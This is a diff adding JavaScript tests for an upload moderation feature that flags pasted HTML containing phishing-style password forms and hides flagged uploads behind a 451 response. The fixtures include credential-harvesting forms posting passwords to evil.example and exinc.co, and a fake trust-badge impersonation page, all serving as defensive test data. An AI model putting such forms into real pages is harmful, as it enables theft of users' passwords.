@@ -2996,3 +2996,47 @@ describe("Daily monitor", () => {
 		expect(JSON.parse(seo.top_paths)[0][0]).toBe("/");
 	});
 });
+
+describe("Upload moderation", () => {
+	it("flags a password form that posts to a third-party host", async () => {
+		const { screenPastedHtml } = await import("../src/moderation.js");
+
+		const phishing = `<html><body>
+			<form action="https://evil.example/collect" method="post">
+				<input type="password" name="pw"><button>Sign in</button>
+			</form></body></html>`;
+		expect(screenPastedHtml(phishing).suspicious).toBe(true);
+
+		const localForm = `<html><body>
+			<form action="/api/login"><input type="password" name="pw"></form></body></html>`;
+		expect(screenPastedHtml(localForm).suspicious).toBe(false);
+
+		const plain = `<html><body><h1>Hello</h1></body></html>`;
+		expect(screenPastedHtml(plain).suspicious).toBe(false);
+
+		// Google flagged exactly this pattern: a fake trust badge next to a
+		// password field on a page claiming another company's domain.
+		const badges = Array.from({ length: 61 }, (_, i) => `brand${i}.com`).join(" ");
+		const impersonation = `<html><body><p>DigiCert Secure Site ${badges}</p>
+			<form action="https://exinc.co/panel"><input type="password"></form></body></html>`;
+		expect(screenPastedHtml(impersonation).suspicious).toBe(true);
+	});
+
+	it("publishes a flagged upload hidden instead of visible", async () => {
+		const phishing = `<form action="https://evil.example/collect"><input type="password" name="pw"></form>`;
+		const response = await fetchWorker(
+			new Request("http://example.com/api/upload", {
+				method: "POST",
+				headers: { "Content-Type": "application/json", Origin: "http://example.com" },
+				body: JSON.stringify({ code: phishing }),
+			})
+		);
+		expect(response.status).toBe(200);
+		const { id } = await response.json();
+		const row = await env.DB.prepare("SELECT reported_at FROM files WHERE id = ?").bind(id).first();
+		expect(row.reported_at).toBeGreaterThan(0);
+
+		const view = await fetchWorker(new Request(`http://example.com/view/${id}`));
+		expect(view.status).toBe(451);
+	});
+});
